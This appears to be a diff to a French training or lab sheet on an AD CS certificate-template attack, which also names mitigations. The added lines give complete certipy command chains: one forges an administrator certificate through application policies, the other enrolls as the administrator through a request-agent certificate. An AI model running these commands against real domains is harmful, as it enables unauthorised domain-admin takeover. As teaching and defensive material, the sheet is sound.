@@ -45,4 +45,6 @@ sections:
       - "**Parade** : patcher la CA, supprimer les modèles v1 inutilisés, resserrer les droits."
   - titre: Outils
     points:
-      - "`certipy req -ca REDFISH-CA -template WebServer -upn administrateur -application-policies 'Client Authentication'`"
+
+      - "Variante A (Application Policies) : `certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template WebServer -upn administrateur@domaine.lab -sid S-1-5-21-…-500 -application-policies 'Client Authentication'`, puis `certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10`."
+      - "Variante B (Certificate Request Agent) : `certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template WebServer -application-policies 'Certificate Request Agent'`, puis `certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User -pfx agent.pfx -on-behalf-of 'DOMAINE\\administrateur'` et `certipy auth`."
